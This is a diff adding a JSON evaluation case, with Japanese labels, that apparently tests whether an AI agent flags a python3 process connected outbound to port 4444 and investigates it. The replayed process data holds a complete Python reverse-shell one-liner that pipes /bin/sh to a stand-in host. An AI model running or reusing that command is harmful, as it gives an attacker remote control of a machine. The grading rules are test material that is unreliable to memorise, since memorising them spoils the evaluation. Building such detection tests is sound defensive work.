@@ -1,0 +1,86 @@
+{
+  "schema_version": 1,
+  "id": "dev-02-anomaly-outbound",
+  "title": "異常: python3から外部の4444番への発信(2ステップ)",
+  "category": "anomaly",
+  "truth": "suspicious",
+  "kind": "loop",
+  "max_steps": 2,
+  "ss_lines": [
+    "tcp LISTEN 0 128 0.0.0.0:22 0.0.0.0:* users:((\"sshd\",pid=612,fd=3))",
+    "tcp LISTEN 0 128 127.0.0.1:3306 0.0.0.0:* users:((\"mysqld\",pid=891,fd=3))",
+    "tcp LISTEN 0 128 127.0.0.1:631 0.0.0.0:* users:((\"cupsd\",pid=733,fd=3))",
+    "tcp ESTAB 0 0 192.0.2.10:22 198.51.100.23:51422 users:((\"sshd\",pid=4021,fd=3))",
+    "tcp ESTAB 0 0 192.0.2.10:44312 203.0.113.80:443 users:((\"firefox-esr\",pid=5120,fd=3))",
+    "tcp ESTAB 0 0 192.0.2.10:51890 203.0.113.5:4444 users:((\"python3\",pid=7788,fd=3))"
+  ],
+  "identities": {
+    "boot_id": "eval-boot-0001",
+    "start_times": {
+      "612": "6120",
+      "891": "8910",
+      "733": "7330",
+      "4021": "40210",
+      "5120": "51200",
+      "7788": "77880"
+    }
+  },
+  "tool_replay": [
+    {
+      "action": "inspect_process",
+      "args": {
+        "pid": 7788
+      },
+      "result": {
+        "status": "ok",
+        "pid": 7788,
+        "comm": "python3",
+        "uid": 1000,
+        "exe": "/usr/bin/python3.13",
+        "cmdline": [
+          "python3",
+          "-c",
+          "import socket,subprocess,os;s=socket.socket();s.connect(('203.0.113.5',4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);subprocess.call(['/bin/sh','-i'])"
+        ]
+      }
+    }
+  ],
+  "expected": {
+    "must": [
+      {
+        "id": "mentions-target",
+        "kind": "text",
+        "class": "miss",
+        "pattern": "4444|7788",
+        "note": "外部4444番への発信(PID 7788)に触れていること"
+      },
+      {
+        "id": "investigates-target",
+        "kind": "next_action",
+        "class": "miss",
+        "action": "inspect_process",
+        "args": {
+          "pid": 7788
+        },
+        "note": "PID 7788の調査を提案すること"
+      }
+    ],
+    "must_not": [
+      {
+        "id": "no-high-confidence-dismissal",
+        "kind": "text",
+        "class": "miss",
+        "pattern": "問題(は)?(ない|なし|ありません)|安全で|正当な|無害|不審ではない|心配(は)?(ない|ありません)",
+        "where": [
+          "hypotheses"
+        ],
+        "confidence": [
+          "high"
+        ]
+      }
+    ],
+    "human_review": [
+      "2ステップ目で、cmdlineの内容(ソケットを/bin/shへつなぐ)を根拠として説明しているか"
+    ]
+  }
+}
